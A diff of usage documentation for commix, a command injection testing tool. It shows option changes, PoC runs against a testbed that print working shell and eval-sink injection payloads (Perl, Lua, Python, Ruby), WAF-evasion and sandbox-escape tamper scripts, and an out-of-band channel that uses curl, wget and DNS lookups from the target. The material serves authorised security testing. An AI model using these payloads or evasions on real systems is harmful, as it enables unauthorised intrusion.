@@ -47,8 +47,7 @@ Options:
 
     -u URL, --url=URL   Target URL.
     --url-reload        Reload target URL after command execution.
-    -l LOGFILE          Parse target from HTTP proxy log file (or HAR
-                        export).
+    -l LOGFILE          Parse target from HTTP proxy log file (or HAR export).
     -m BULKFILE         Scan multiple targets given in a textual file.
     -r REQUESTFILE      Load HTTP request from a file.
     --crawl=CRAWLDEPTH  Crawl the website starting from the target URL
@@ -243,8 +242,8 @@ Options:
     --code=CODE         HTTP code to match when the injected condition is
                         true.
     --lengths           Compare pages based only on their content length.
-    --null-connection   Retrieve the boolean-based page's length without
-                        its body.
+    --null-connection   Retrieve the boolean-based page's length without its
+                        body.
     --mine-params       Mine for hidden (unlinked) parameters to test.
     --mine-endpoints    Mine for endpoints named in the scripts a page loads.
     --jwt               Check the request's JSON Web Token and test its 'kid'.
@@ -1008,9 +1007,14 @@ to one another:
 > [!NOTE]
 > - A character the output turns out to hold but the charset left out is still searched for, the
 long way, rather than given up on - so a charset that accounts for most of the output costs only
-the characters it missed. One that leaves out a character outside the range it spans at all (a
-space, below every character of `"0123456789abcdef"`) cannot reach it, and that character comes
-back as `?` with a word about the charset beside the retrieved output.
+the characters it missed. That holds for a character sitting between the charset's own, in a gap it
+skipped over. One sitting outside the span the charset covers is not reached, below it (a space,
+below every character of `"0123456789abcdef"`) or above it alike, and comes back as `?` with a word
+about the charset beside the retrieved output - the search asks whether the byte is at least some
+ordinal, so a byte above the charset answers yes to all of them and settles on the charset's last
+character, which is asked for by name before it is believed and reported unread where it does not
+hold. Without `--charset` the pool is commix's own, and a byte above it is looked for in the rest
+of the range a byte can be, so output that is not ASCII is still read.
 > - It is a statement about what the output is made of, not a filter applied to it.
 
 ### Check internet access before scanning
@@ -1744,23 +1748,23 @@ python commix.py --url="http://commix-testbed/scenarios/cookie/cookie(classic).p
 confirmed injectable via all four techniques:
 
 ```text
-Identified the following injection point(s) with a total of 58 HTTP(S) requests:
+Identified the following injection point(s) with a total of 53 HTTP(S) requests:
 Parameter: addr (Cookie)
  * Technique: Results-based
  * Type: Classic command injection
- * Payload: 127.0.0.1;echo DDKZJD$((7+44))$(echo DDKZJD)DDKZJD;
+ * Payload: 127.0.0.1;echo DNNYBR$((43+26))$(echo DNNYBR)DNNYBR;
 
  * Technique: Boolean-based
  * Type: Blind command injection
- * Payload: 127.0.0.1&&RNV="$(echo WKNWNY)"&&[ ${#RNV} -eq 6 ]&&:
+ * Payload: 127.0.0.1;NLZ="$(echo XIRYAB)";[ ${#NLZ} -eq 6 ];
 
  * Technique: Time-based
  * Type: Blind command injection
- * Payload: 127.0.0.1&sleep 0 &&RNV=$(echo LXTHYW)&&RNV1=${#RNV}&&[ 6 -eq $RNV1 ]&&sleep 5&&:
+ * Payload: 127.0.0.1;NLZ=$(echo QEWTAJ);NLZ1=${#NLZ};sleep $((5*(6==$NLZ1)));
 
  * Technique: File-based
  * Type: Blind command injection
- * Payload: 127.0.0.1&&echo PBLMZA >/var/www/commix-testbed.com/public_html/PBLMZA.txt&&:
+ * Payload: 127.0.0.1;echo YJUPNQ >/var/www/html/YJUPNQ.txt;
 ```
 
 ### Load cookies from a file
@@ -3215,11 +3219,22 @@ Option: `--tamper=TAMPER`
 
 This option applies one or more tamper scripts to the injection payloads, to get past Web Application Firewalls, filters, or input validation. Several scripts can be combined by separating their names with commas, and they are applied in a fixed order regardless of how they are listed. Use `--list-tampers` to see what is available.
 
+A filtered whitespace does not have to be named here. Where nothing is confirmed with a plain one, commix offers to go around it rather than giving up:
+
+```text
+Do you want commix to try again in case plain whitespace is being filtered (e.g. by using whitespace tamper script(s))? [Y/n] Y
+[info] Loading tamper module 'space2ifs'.
+[info] POST parameter 'addr' appears to be injectable via results-based classic command injection technique.
+```
+
+Answering yes sends the techniques around again with `${IFS}` in place of each space, and again with a tab where `$` turns out to be filtered along with the whitespace. Answering no leaves the run as it was. Naming the script here instead skips the question and pins the payload to that one substitute from the start, which is what makes it worth naming when a particular target needs exactly one of them.
+
 > [!NOTE]
 > - Combinations that would corrupt each other's output are rejected up front, with a message naming both scripts.
 > - Single-quoted parts of a payload and shell keywords are left untouched, since rewriting either would stop the payload from running.
-> - Providing this option also settles the matter when a WAF/IPS is detected: commix keeps to the scripts given here, rather than choosing any of its own.
+> - Providing this option settles the matter wherever commix would otherwise reach for a script itself - a detected WAF/IPS, or a filter it could not get a payload past: it keeps to the scripts given here rather than adding any of its own on top.
 > - A whitespace character picked by a script (e.g. `${IFS}`) suits the operating system it was picked for, so with multiple targets the choice is made again for each one.
+> - A script reached for on its own belongs to the parameter it was reached for, and is dropped before the next one is tested - what got past one parameter's filter says nothing about the next, and a substitute carried over is one more thing the next filter may block.
 
 ```bash
 python commix.py --url="http://commix-testbed/scenarios/filters/no_space.php" --data="addr=127.0.0.1" --tamper="space2ifs,randomcase"
@@ -3296,12 +3311,13 @@ Option: `--eval[=LANG]`
 
 commix tests for command injection by default. This switch points the same techniques at code the application evaluates at runtime instead, through `eval()` or a function like it (e.g. `assert()`, or `preg_replace()` with the `/e` modifier in `PHP`). What is injected changes; how execution is proven does not, so this combines with [`--technique`](https://github.com/commixproject/commix/wiki/Usage#select-techniques-to-use-during-testing).
 
-Given on its own it covers every language that is supported - currently `php`, `python`, `ruby`, `javascript` and `powershell`. Naming one (e.g. `--eval="php"`) limits it to that language; short names are accepted, so `--eval="py"` and `--eval="python"` are the same, as they are for [`--interpreter`](https://github.com/commixproject/commix/wiki/Usage#use-an-alternative-interpreter-for-payloads) - `--eval="rb"`/`--eval="ruby"`, `--eval="js"`/`--eval="javascript"` and `--eval="ps"`/`--eval="powershell"` likewise.
+Given on its own it covers every language that is supported - currently `php`, `python`, `ruby`, `javascript`, `powershell`, `perl` and `lua`. Naming one (e.g. `--eval="php"`) limits it to that language; short names are accepted, so `--eval="py"` and `--eval="python"` are the same, as they are for [`--interpreter`](https://github.com/commixproject/commix/wiki/Usage#use-an-alternative-interpreter-for-payloads) - `--eval="rb"`/`--eval="ruby"`, `--eval="js"`/`--eval="javascript"`, `--eval="ps"`/`--eval="powershell"` and `--eval="pl"`/`--eval="perl"` likewise - `lua` is short enough that it needs no abbreviation of its own.
 
 > [!NOTE]
 > - Every technique reaches the code injection sink, so `--eval` on its own tests all of them - results-based and blind code injection - and the out-of-band channel carries whichever sink it is given too.
 > - Naming none probes each supported language in turn, stopping at the first that answers, because nothing the target says identifies which language is evaluating the string. Where the heuristic recognises one, the techniques that follow speak that one rather than searching again - so the cost of the sweep is paid once, in the heuristic, and not again per technique.
 > - When the heuristic test sees a parameter reaching such a function and this switch was not given, commix says so and asks whether to test for it; answering no carries on with the command injection tests.
+> - A shell reads a command substitution the same way an evaluated language does, so a parameter that only reaches a shell can still answer a code injection payload. Where the parameter proves injectable and nothing identified an evaluation sink, commix says so and suggests re-running without the switch, which tells the two apart.
 > - `--technique="e"` selected this before the switch existed; it is no longer accepted, and this switch replaces it.
 > - Some [tamper scripts](https://github.com/commixproject/commix/wiki/Usage#available-tamper-scripts) apply to an evaluation sink alone, rewriting the function a payload calls rather than the command it runs - `phphexname`, `phpconcat` and `phpserverheaders` for `PHP`, `pyhexname` for `Python`. They are skipped where the sink is a shell.
 
@@ -3329,6 +3345,58 @@ Parameter: user (POST)
  * Type: Classic code injection
  * Payload: test'+`echo XGTIFG`+`echo $((0+71))`+`echo XGTIFG`+`echo XGTIFG`+'
 Web application technology: 'Apache 2.4.7, RB'
+Command shell type: 'POSIX'
+[info] Executing operating system command: 'id'.
+Execution output: 'uid=33(www-data) gid=33(www-data) groups=33(www-data)'
+```
+
+`perl` reaches the same shape of sink through Perl's own `eval`:
+
+```bash
+python commix.py --url="http://commix-testbed/scenarios/perl/eval.pl" --data="user=test" --eval=perl --technique=r --os-cmd="id"
+```
+
+> [!NOTE]
+> Perl's own double-quoted strings and backticks interpolate a bare `$name`/`@array`, including the
+> handful of one-punctuation-character special variables (`$(`, `$0`, ...) - so the grammar embeds
+> a payload's command inside `${\"..."}`, interpolating one Perl expression's own value as-is rather
+> than reading its text for more of either to interpolate.
+
+**PoC (verified against `http://localhost:8080`):**
+```text
+Identified the following injection point(s) with a total of 12 HTTP(S) requests:
+Parameter: user (POST)
+ * Technique: Results-based
+ * Type: Classic code injection
+ * Payload: test'.`${\"echo RXVTKZ"}`.`${\"echo $((87+78))"}`.`${\"echo RXVTKZ"}`.`${\"echo RXVTKZ"}`.'
+Web application technology: 'Apache 2.4.7, PL'
+Command shell type: 'POSIX'
+[info] Executing operating system command: 'id'.
+Execution output: 'uid=33(www-data) gid=33(www-data) groups=33(www-data)'
+```
+
+`lua` reaches the same shape of sink, compiled and run with `load`/`loadstring`:
+
+```bash
+python commix.py --url="http://commix-testbed/scenarios/lua/eval.lua" --data="user=test" --eval=lua --technique=r --os-cmd="id"
+```
+
+> [!NOTE]
+> Lua strings never interpolate anything they hold - no `$name` the way Perl reads one, no `#{}` the
+> way Ruby does - so the grammar embeds a payload's command straight into `io.popen("...")` with
+> nothing but its own backslash and closing quote escaped. The one thing this grammar does have to
+> guard is `..` itself: it binds tighter than `and`/`or`, so halt()'s own stand-in for a ternary is
+> wrapped whole, or the payload's own concatenation around it would reach past the `or` into just
+> one side of it.
+
+**PoC (verified against `http://localhost:8080`):**
+```text
+Identified the following injection point(s) with a total of 10 HTTP(S) requests:
+Parameter: user (POST)
+ * Technique: Results-based
+ * Type: Classic code injection
+ * Payload: test'..io.popen("echo PANQUC"):read("*a")..io.popen("echo $((53+28))"):read("*a")..io.popen("echo PANQUC"):read("*a")..io.popen("echo PANQUC"):read("*a")..'
+Web application technology: 'Apache 2.4.7, LUA'
 Command shell type: 'POSIX'
 [info] Executing operating system command: 'id'.
 Execution output: 'uid=33(www-data) gid=33(www-data) groups=33(www-data)'
@@ -3489,6 +3557,10 @@ This option defines the maximum length of output data to be retrieved during tim
 > [!NOTE]
 > - Decreasing this value can speed up scans but may truncate output.
 > - Increasing it may slow the scan and risk longer delays on slow or unstable targets.
+> - This caps the reading, not the finding: the output's length is worked out in full first, so a
+run past the cap knows how long the output really is and says so - "the output is N characters
+long, and this run reads M of them" - then reads the first M. What is handed back is the start of a
+length stated outright, rather than a shorter output that would read like a whole one.
 
 ```bash
 python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --technique=t --maxlen=500 
@@ -3528,23 +3600,23 @@ python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?
 **PoC:** left unrestricted, all four techniques confirm,
 the value baked straight into the sleep condition of the time-based and file-based payloads:
 ```text
-Identified the following injection point(s) with a total of 72 HTTP(S) requests:
+Identified the following injection point(s) with a total of 64 HTTP(S) requests:
 Parameter: addr (GET)
  * Technique: Results-based
  * Type: Classic command injection
- * Payload: 127.0.0.1;echo AHWRKN$((1+56))$(echo AHWRKN)AHWRKN;
+ * Payload: CNE;echo NTATIN$((56+4))$(echo NTATIN)NTATIN;
 
  * Technique: Boolean-based
  * Type: Blind command injection
- * Payload: 127.0.0.1;KWE="$(echo JJVPLL)";if [ ${#KWE} -eq 6 ];then echo ECNDYB;fi;
+ * Payload: CNE;KVZ="$(echo TCNXDG)";if [ ${#KVZ} -eq 6 ];then echo UVKESD;fi;
 
  * Technique: Time-based
  * Type: Blind command injection
- * Payload: 127.0.0.1&KWE=$(echo CHYELI)&&[ 6 -eq ${#KWE} ]&&sleep 5.0&
+ * Payload: CNE|[ 6 -ne $(printf '%s' "USUTRU" | wc -c) ]||sleep 5.0|:
 
  * Technique: File-based
  * Type: Blind command injection
- * Payload: 127.0.0.1;echo SGAGEY >/var/www/html/SGAGEY.txt;
+ * Payload: CNE|echo PKKEKZ >/var/www/html/PKKEKZ.txt|:
 ```
 
 ### Set web server temporary directory path for file uploads
@@ -3566,19 +3638,19 @@ Identified the following injection point(s) with a total of 63 HTTP(S) requests:
 Parameter: addr (GET)
  * Technique: Results-based
  * Type: Classic command injection
- * Payload: 127.0.0.1;echo XDWDXN$((57+35))$(echo XDWDXN)XDWDXN;
+ * Payload: YJH;echo PODAQH$((15+43))$(echo PODAQH)PODAQH;
 
  * Technique: Boolean-based
  * Type: Blind command injection
- * Payload: 127.0.0.1&&VQJ="$(echo KLMNOY)"&&[ ${#VQJ} -eq 6 ]&&:
+ * Payload: YJH;RRT="$(echo UMCGTP)";if [ ${#RRT} -eq 6 ];then echo HEOUUJ;fi;
 
  * Technique: Time-based
  * Type: Blind command injection
- * Payload: 127.0.0.1&sleep 0 &&VQJ=$(echo AGRTLV)&&VQJ1=${#VQJ}&&[ 6 -eq $VQJ1 ]&&sleep 5&&:
+ * Payload: YJH;RRT=$(echo ACMFKN);RRT1=${#RRT};sleep $((5*(6==$RRT1)));
 
  * Technique: File-based
  * Type: Blind command injection
- * Payload: 127.0.0.1;echo MOAZPJ >/var/www/html/MOAZPJ.txt;
+ * Payload: YJH;echo RLVLOO >/var/www/html/RLVLOO.txt;
 ```
 
 ### Set web server document root directory for file operations
@@ -3675,26 +3747,28 @@ four techniques confirm (the time-based and file-based payloads join `import tim
 `time.sleep(...)` with a real carriage return, which is why they visually overlap on a real
 terminal):
 ```text
-Identified the following injection point(s) with a total of 63 HTTP(S) requests:
+Identified the following injection point(s) with a total of 64 HTTP(S) requests:
 Parameter: addr (GET)
  * Technique: Results-based
  * Type: Classic command injection
- * Payload: HEY;python3 -c "print('KMQVPG'+str(int(32+50))+'KMQVPG'+'KMQVPG')";
+ * Payload: WSX;python3 -c "print('BYHVRN'+str(int(24+86))+'BYHVRN'+'BYHVRN')";
 
  * Technique: Boolean-based
  * Type: Blind command injection
- * Payload: HEY;OER="$(echo AKOWIN)";if [ ${#OER} -eq 6 ];then echo YYLPZO;fi;
+ * Payload: WSX;UPO="$(echo MHTPIH)";if [ ${#UPO} -eq 6 ];then echo UIFBMX;fi;
 
  * Technique: Time-based
  * Type: Blind command injection
- * Payload: HEY&[ 6 -eq $(python3 -c "print(len('SLCPFL'))") ]&&$(python3 -c "import time
-time.sleep(5)")&
+ * Payload: WSX|[ 6 -ne $(python3 -c "print(len('SWRDZG'))") ] ||$(python3 -c "import time
+time.sleep(0)") |$(python3 -c "import time
+time.sleep(5)")|:
 
  * Technique: File-based
  * Type: Blind command injection
- * Payload: HEY&$(python3 -c "f=open('/var/www/html/BVABDL.txt','w')
-f.write('BVABDL')
-f.close()")&
+ * Payload: WSX|$(python3 -c "f=open('/var/www/html/FXNAQR.txt','w')
+f.write('FXNAQR')
+f.close()
+")|:
 ```
 
 ### Execute a single OS command on the target and show output
@@ -3880,10 +3954,10 @@ Proved exploitation of the following injection point(s):
 python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --os="Windows"
 ```
 
-**PoC (a Unix-like target):** exactly the mismatch the NOTE above describes - commix asks whether to continue with the OS named or the one it found, and under `--batch` keeps the one it found:
+**PoC (a Unix-like target):** exactly the mismatch the NOTE above describes - commix names both operating systems and asks which to settle on, and under `--batch` keeps the one it found:
 ```text
 [warning] Identified a different operating system (i.e. 'Unix-like') than the one you defined (i.e. 'Windows').
-How do you want to proceed? [(C)ontinue/(s)kip] S
+How do you want to proceed? [(K)eep the identified 'Unix-like'/(f)orce the defined 'Windows'/(q)uit] K
 ```
 
 ### Specify MSF installation path
@@ -3945,6 +4019,7 @@ The channel backs the heuristic test as well. The results-based heuristic reads 
 
 > [!NOTE]
 > - The channel is opt-in, because by default it involves a public third-party server. Use `--oob-server` to keep everything in-house.
+> - Left unset, commix registers against the public `oast.fun` first and, if that one does not answer, against five more public `interactsh` servers in turn (`oast.pro`, `oast.live`, `oast.site`, `oast.online`, `oast.me`) before giving up.
 > - Supplying any other `--oob-*` option turns the channel on by itself.
 > - The target needs a way out. On Unix-like systems commix tries `curl`, `wget` and `python`, plus a name lookup (`nslookup`, falling back to `getent hosts`, `host` and `ping`, since none of them is present everywhere). Windows targets try `curl.exe` (shipped in System32 since Windows 10 1803), a name lookup, and `powershell` - `certutil` is deliberately left out, as it blocks for over a minute per request.
 > - Both kinds of client are tried, and the one that carries output back whole is preferred: an HTTP client wins when it reaches the server, and the name lookup is the fallback for a host that lets nothing else out. The finding names the channel it came back over, e.g. `out-of-band (over DNS) blind technique`.
@@ -4629,51 +4704,114 @@ python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?
 ### Available tamper scripts
 
 The scripts below ship with commix and can be selected with `--tamper`, individually or several at a
-time. The same list is printed by `--list-tampers`.
+time. `--list-tampers` prints the same scripts, in alphabetical order rather than the groups used
+here. On disk they sit under `src/tamper/` in the same
+groups as the sections below, one folder per group - but `--tamper=` always takes the bare script
+name regardless, never the folder it lives in (`--tamper=nashornexec`, not
+`--tamper=eval.javascript.nashornexec`).
 
 Each script declares what it is compatible with, and commix skips one that does not apply to the
 target or the technique in use rather than producing a payload that cannot work. The **Applies to**
 column below records those restrictions.
 
+| Group | Count | Rewrites |
+|---|---|---|
+| Code injection | 11 | what an `--eval` language's own grammar produces, one script per language |
+| Quoting | 12 | characters, so a command name, path or whole payload no longer looks the way a filter expects |
+| Whitespace | 9 | the space between a command and its arguments |
+| Obfuscation | 10 | the command itself - its name, its path, the order its characters come in |
+| Timing | 3 | what the delay-based techniques wait with |
+| Other | 2 | something other than the command - a request header, or the locale the payload measures in |
+
+#### Code injection
+
+Each of these rewrites what the grammar for one `--eval` language itself produces, reaching a sink
+that cannot run that output unchanged - never a shell, and skipped entirely for every other
+language.
+
 | Script | Applies to | Description |
 |---|---|---|
-| `ansiquote` | ANSI-C quoting, not eval | Rewrites the command names and paths in a given payload as ANSI-C quoted hex ($'\x63\x61\x74'). |
-| `ansiquoteoctal` | ANSI-C quoting, not eval | Rewrites the command names and paths in a given payload as ANSI-C quoted octal ($'\143\141\164'), for a filter blocking every letter (including the 'x' `ansiquote`'s hex escapes need). |
-| `backslashes` | POSIX shell, not eval | Adds back slashes (\) between the characters in a given payload. |
-| `backticks` | POSIX shell, not `--interpreter` | Uses backticks (&#96;) instead of "$()" for command substitution in a given payload. |
-| `caret` | **Windows** | Adds caret symbol (^) between the characters in a given payload. |
-| `cmd2loop` | POSIX shell, not eval | Wraps the payload's command in a single-iteration "for" loop, so it is reached through a shell keyword instead of a separator. |
-| `cmd2redir` | POSIX shell | Rewrites a user-supplied "command path" as "command<>path", folding the one space between them into a redirection operator instead, for a target that lets no whitespace through at all. |
-| `cmd2var` | POSIX shell | Splits the name of the user-supplied operating system command across unset shell variables. |
-| `cmd2wildcard` | POSIX shell | Replaces the paths in the user-supplied operating system command with wildcards (/[b]in/[c]at). |
-| `dashlesstest` | POSIX shell, not eval | Runs `test`'s numeric comparisons without a "-" of their own - equality as string comparison, ordering through `expr`, whichever side of the comparison holds the plain number - for a target that strips a bare "-" outright. |
-| `dollaratsigns` | POSIX shell, not eval | Adds dollar sign followed by an at-sign ($@) between the characters in a given payload. |
-| `dollarstars` | POSIX shell, not eval | Adds dollar sign followed by an asterisk ($*) between the characters in a given payload. |
-| `doublequotes` | not eval | Adds double quotes (") between the characters in a given payload. |
-| `multiplespaces` | any | Adds multiple spaces around operating system commands in a given payload. |
-| `nested` | POSIX shell, not eval | Adds double quotes (") around a given payload. |
 | `phpconcat` | PHP code injection only | Runs the command through a PHP function named in concatenated pieces ('she'.'ll_e'.'xec'). |
 | `phphexname` | PHP code injection only | Runs the command through a PHP function named in hex ("\x73\x68\x65\x6c\x6c\x5f\x65\x78\x65\x63"). |
 | `phpnoletters` | PHP code injection only | Runs the payload with no ASCII letter in it, reaching PHP's own execution functions through a name built from octal escapes ("\143\141\154\154..."), for a filter that rejects any letter outright. |
+| `phpnosymbols` | PHP code injection only | Rewrites the three places a PHP eval-sink payload still carries a digit, a quote or a semicolon, for a target rejecting all three at once (along with '$' and '_', which the payload never needed in the first place). |
 | `phpserverheaders` | PHP code injection only, not time-related | Moves the function and the command out of the payload and into HTTP headers it reads back through `$_SERVER`. |
-| `printf2echo` | POSIX shell, not eval | Replaces the printf-based ASCII to Decimal `printf "%d" "'$char'"` with `echo -n $char | od -An -tuC | xargs`. |
-| `printfoctal` | POSIX shell, not eval | Rewrites the command names and paths in a given payload as a command substitution of `printf`'s own octal escapes (`$(printf '\143\141\164')`), needing nothing beyond a strict POSIX shell - unlike `ansiquote`/`ansiquoteoctal`, it works against `dash` too, not only `bash`/`ksh`/`zsh`. |
+| `pybuiltinsescape` | Python code injection only | Reaches every bare builtin the payload calls - `__import__`, `open`, `len`, `ord`, `chr` and the rest - through the subclasses of `object`, for a sink evaluating Python with `{"__builtins__": {}}` rather than its real ones. |
 | `pyhexname` | Python code injection only | Runs the command through a Python module and function named in hex ("\x6f\x73", "\x70\x6f\x70\x65\x6e"). |
-| `randomcase` | POSIX shell | Replaces each character in a user-supplied OS command with a random case. |
-| `rev` | POSIX shell | Reverses (characterwise) the user-supplied operating system commands in a given payload. |
+| `basicobjectescape` | Ruby code injection only | Runs the whole payload with `Kernel` as `self` (`::Kernel.instance_eval{ ... }`), for a sink evaluating Ruby inside a `BasicObject` instance rather than a plain `eval()`. |
+| `jsvmescape` | JavaScript code injection only | Reaches the payload's own `require()` through the constructor chain (`this.constructor.constructor("return process")()`), for a sink evaluating inside a Node `vm` sandbox rather than a plain `eval()`. |
+| `nashornexec` | JavaScript code injection only | Rewrites the payload's own `require()` calls into a Java-interop shim, and its `trimEnd()` into an ECMAScript-5 equivalent, for a sink evaluating JavaScript through Java's Nashorn engine rather than Node. |
+| `luadebugescape` | Lua code injection only | Reaches the payload's own `os`/`io` calls through `debug.getregistry()._LOADED`, for a sink evaluating Lua with a restricted environment that leaves them out of it. |
+
+#### Quoting
+
+Insert, wrap or re-encode characters so a command name, path or whole payload no longer appears the
+way a filter's own signature expects it.
+
+| Script | Applies to | Description |
+|---|---|---|
+| `doublequotes` | not eval | Adds double quotes (") between the characters in a given payload. |
+| `ansiquote` | ANSI-C quoting, not eval | Rewrites the command names and paths in a given payload as ANSI-C quoted hex ($'\x63\x61\x74'). |
+| `ansiquoteoctal` | ANSI-C quoting, not eval | Rewrites the command names and paths in a given payload as ANSI-C quoted octal ($'\143\141\164'), for a filter blocking every letter (including the 'x' `ansiquote`'s hex escapes need). |
+| `backslashes` | POSIX shell, not eval | Adds back slashes (\) between the characters in a given payload. |
+| `backticks` | POSIX shell, not `--interpreter` | Writes command substitution with backticks (&#96;) rather than `$()`, from the point the script is taken on - so every payload of the run carries it, the first one included. A backtick cannot hold another one, so the separators that nest a substitution rather than chain two commands (`&` and `&&`) keep their older, variable-based shape while this is in use. |
+| `dollaratsigns` | POSIX shell, not eval | Adds dollar sign followed by an at-sign ($@) between the characters in a given payload. |
+| `dollarstars` | POSIX shell, not eval | Adds dollar sign followed by an asterisk ($*) between the characters in a given payload. |
+| `nested` | POSIX shell, not eval | Adds double quotes (") around a given payload. |
+| `printfoctal` | POSIX shell, not eval | Rewrites the command names and paths in a given payload as a command substitution of `printf`'s own octal escapes (`$(printf '\143\141\164')`), needing nothing beyond a strict POSIX shell - unlike `ansiquote`/`ansiquoteoctal`, it works against `dash` too, not only `bash`/`ksh`/`zsh`. |
 | `singlequotes` | POSIX shell, not eval | Adds single quotes (') between the characters in a given payload. |
-| `slash2env` | POSIX shell, not eval | Replaces slashes (/) with environment variable value "${PATH%%u*}". |
-| `sleep2ping` | POSIX shell, time-related only | Replaces "sleep" with the wait between "ping" packets in a given payload. |
-| `sleep2timeout` | time-related only | Replaces "sleep" with "timeout" command in a given payload. |
-| `sleep2usleep` | POSIX shell, time-related only | Replaces "sleep" with "usleep" command in a given payload. |
-| `space2brace` | brace expansion | Replaces the space character (%20) with a brace expansion ({a,b}) in a given payload. |
-| `space2htab` | any | Replaces space character (%20) with horizontal tab (%09) in a given payload. |
-| `space2ifs` | POSIX shell | Replaces space character (%20) with the internal field separator ($IFS) in a given payload. |
-| `space2ifsraw` | POSIX shell | Replaces space character (%20) with '$IFS$9' (no braces, no quotes) in a given payload, for a filter that blocks both at once. |
-| `space2plus` | any | Replaces space character (%20) with plus (+) in a given payload. |
-| `space2vtab` | **Windows** | Replaces space character (%20) with vertical tab (%0b) in a given payload. |
 | `unicodequote` | POSIX shell, not eval | Replaces single quotes (') with the fullwidth apostrophe (U+FF07, ＇) in a given payload, for a filter that strips a literal quote before a later Unicode normalization step folds it back into one. |
 | `uninitializedvariable` | POSIX shell, not eval | Adds (randomly generated) uninitialized bash variables between the characters of each command in a given payload. |
+
+#### Whitespace
+
+Replace or remove the space character a signature expects between a command and its arguments.
+
+| Script | Applies to | Description |
+|---|---|---|
+| `multiplespaces` | any | Adds multiple spaces around operating system commands in a given payload. |
+| `space2htab` | any | Replaces space character (' ') with horizontal tab (%09) in a given payload. |
+| `space2plus` | any | Replaces space character (' ') with plus (+) in a given payload. |
+| `cmd2redir` | POSIX shell | Rewrites a user-supplied 'command path' as 'command<>path', folding the one space between them into a redirection operator instead, for a target that lets no whitespace through at all. |
+| `space2brace` | brace expansion | Replaces the space character (' ') with a brace expansion ({a,b}) in a given payload. |
+| `space2ifs` | POSIX shell | Replaces space character (' ') with the internal field separator ($IFS) in a given payload. |
+| `space2ifsraw` | POSIX shell | Replaces space character (' ') with '$IFS$9' (no braces, no quotes) in a given payload, for a filter that blocks both at once. |
+| `space2randomblank` | POSIX shell | Replaces every occurrence of the payload's own whitespace with one drawn independently from a small set of equivalents (a tab, `${IFS}`, `$IFS$9`), rather than the one substitute every other `space2*` script settles on for the whole payload. |
+| `space2vtab` | **Windows** | Replaces space character (' ') with vertical tab (%0b) in a given payload. |
+
+#### Obfuscation
+
+Rewrite the command itself - its name, its path, the order its characters come in - so what a filter
+reads no longer matches what it is looking for.
+
+| Script | Applies to | Description |
+|---|---|---|
+| `cmd2loop` | POSIX shell, not eval | Wraps the payload's command in a single-iteration 'for' loop, so it is reached through a shell keyword instead of a separator. |
+| `cmd2var` | POSIX shell | Splits the name of the user-supplied operating system command across unset shell variables. |
+| `cmd2wildcard` | POSIX shell | Replaces the paths in the user-supplied operating system command with wildcards (/[b]in/[c]at). |
+| `dashlesstest` | POSIX shell, not eval | Runs `test`'s numeric comparisons without a "-" of their own - equality as string comparison, ordering through `expr`, whichever side of the comparison holds the plain number - for a target that strips a bare "-" outright. |
+| `noletters` | POSIX shell, not eval | Rewrites a bare command name in a given payload as a filename glob of the same length (echo -> /???/????), resolved by the shell against '/bin' rather than typed as a word. Only reaches a target whose '/bin' holds exactly one file of that length; an ambiguous match is left as the glob and fails outright. |
+| `printf2echo` | POSIX shell, not eval, pipe separator only | Replaces the printf-based ASCII to Decimal `printf '%d' "'$char"` with `echo -n $char \| od -An -tuC \| xargs`. The two pipes cannot be written out of it, so it is written only where a pipe is the separator being proved - under any other one they would be operators of its own. `od` counts unsigned, so the arithmetic that brings a signed reading back into range goes out with the reading itself. |
+| `randomcase` | any | Replaces each character in a user-supplied OS command's name with a random case, read back by `awk` where the shell cares which case it was given. Only the name, on either target - a fold over the arguments would lower their own letters with it. |
+| `rev` | POSIX shell | Reverses (characterwise) the user-supplied operating system commands in a given payload - read back by `awk` where the separator under test is a `;` or a newline, and by `rev` through a pipe where it is anything else. |
+| `slash2env` | POSIX shell, not eval | Replaces slashes (/) with environment variable value '${PATH%%u*}'. |
+| `caret` | **Windows** | Adds caret symbol (^) between the characters in a given payload. |
+
+#### Timing
+
+Swap what the delay-based techniques ask the shell to wait with.
+
+| Script | Applies to | Description |
+|---|---|---|
+| `sleep2timeout` | time-related only | Replaces 'sleep' with 'timeout' command in a given payload. |
+| `sleep2ping` | POSIX shell, time-related only | Replaces 'sleep' with the wait between 'ping' packets in a given payload. |
+| `sleep2usleep` | POSIX shell, time-related only | Replaces 'sleep' with 'usleep' command in a given payload. |
+
+#### Other
+
+| Script | Applies to | Description |
+|---|---|---|
+| `bytelength` | POSIX shell, not eval | Pins the locale a payload measures its own output in, so a length counted by the shell agrees with the byte the retrieval asks for - for a target whose `/bin/sh` counts characters rather than bytes (`bash` or `ksh` in a UTF-8 locale). There the length comes back short on any output that is not ASCII, truncating whatever follows the first such character; output that is all ASCII cannot disagree, which is why this is not applied to every run. Worth reaching for where less came back than was expected. |
 | `xforwardedfor` | any | Appends a fake HTTP header 'X-Forwarded-For' (and similar). |
 
 "POSIX shell" names what the script's syntax needs - `$IFS`, backticks, `printf` and the like - and
@@ -4716,13 +4854,13 @@ This option displays a list of tamper scripts included with commix. These script
 python commix.py --list-tampers
 ```
 
-**PoC:** the first few of the thirty-eight, each with what it does to a payload:
+**PoC:** the first few of the forty-six, each with what it does to a payload:
 ```text
 [info] Listing available tamper scripts.
-ansiquote.py - Rewrites the command names and paths in a given payload as ANSI-C quoted hex ($'\x63\x61\x74').
-ansiquoteoctal.py - Rewrites the command names and paths in a given payload as ANSI-C quoted octal ($'\143\141\164').
-backslashes.py - Adds back slashes (\) between the characters in a given payload.
-backticks.py - Uses backticks (`) instead of "$()" for command substitution in a given payload.
+* jsvmescape.py - Reaches the payload's own require() through the constructor chain, for a sink evaluating inside a Node 'vm' sandbox rather than a plain eval().
+* nashornexec.py - Rewrites the grammar's require() calls into a Java-interop shim, and its one ES2019 string
+* phpconcat.py - Runs the command through a PHP function named in concatenated pieces ('she'.'ll_e'.'xec').
+* phphexname.py - Runs the command through a PHP function named in hex ("\x73\x68\x65\x6c\x6c\x5f\x65\x78\x65\x63").
 ```
 
 ### Alert on successful injection detection
@@ -4809,6 +4947,8 @@ This option disables commix’s heuristic detection of Web Application Firewalls
